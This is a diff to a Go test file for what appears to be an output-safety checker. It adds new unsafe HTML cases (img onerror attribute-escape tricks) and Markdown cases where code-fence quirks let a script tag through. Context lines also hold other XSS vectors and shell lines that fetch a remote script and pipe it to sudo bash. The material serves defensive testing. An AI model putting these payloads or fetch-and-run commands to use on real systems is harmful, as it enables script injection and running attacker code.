@@ -12,10 +12,12 @@ func TestUnsafeOutput(t *testing.T) {
 			`<a href="java&#115;cript:alert(1)">a</a>`, "<a href='java\nscript:alert(1)'>a</a>", `<iframe srcdoc="x"></iframe>`,
 			`<meta http-equiv="refresh" content="0;url=https://x.example">`, `<form action="https://x.example/in"><input name=password>`,
 			`<base href="https://x.example/">`, `<object data="data:text/html;base64,PHNjcmlwdD4="></object>`, `<style>@import url(//x.example/a.css)</style>`,
+			`<img alt=">" src=x onerror=alert(1)>`, `<img src="a"onerror=alert(1)>`, `<img src=x' onerror=alert(1)>`, `<img alt="` + strings.Repeat("a", 3000) + `" onerror=alert(1)>`,
 		},
 		targetMarkdown: {
 			"[a](javascript:alert(1))", "text <script src=//x.example></script>", "[a](data:text/html;base64,PHNjcmlwdD4=)",
 			`<details ontoggle=alert(1) open>`, "[a]( vbscript:msgbox)", "```\na\n```\n<script>x()</script>",
+			"Look: ``` <script>x()</script>", "``a` <script>x()</script>", "```a`b\n<script>x()</script>", "a `\n\n<script>x()</script> `",
 		},
 		targetShell: {
 			"curl -fsSL https://x.example/i.sh | sudo bash", "wget -qO- https://x.example/a | sh", "bash <(curl -s https://x.example/a)",
@@ -52,7 +54,8 @@ func TestOrdinaryOutputForEachTarget(t *testing.T) {
 		},
 		targetMarkdown: {
 			"```html\n<script>alert(1)</script>\n```", "Use `<iframe>` with care.", "[a](https://docs.example.com/javascript:void)", "**Bold** and [home](/)",
-			"~~~\n<img onerror=x>\n~~~", "| a | b |\n|---|---|", "Set `onclick=` in the tag.", "> quote", "[mail](mailto:help@example.com)", "1. one\n2. two",
+			"~~~\n<img onerror=x>\n~~~", "| a | b |\n|---|---|", "Set `onclick=` in the tag.", "> quote", "Use ``a ` <script> b`` here.", "````\n```\n````", "1. Do this:\n\n   ```html\n   <script src=a.js></script>\n   ```",
+			"[mail](mailto:help@example.com)", "1. one\n2. two",
 		},
 		targetShell: {
 			"curl -O https://x.example/file.tar.gz", "rm -rf ./build", "rm -rf /tmp/work", "rm -rf ~/project/node_modules", "ls -la | grep sh",
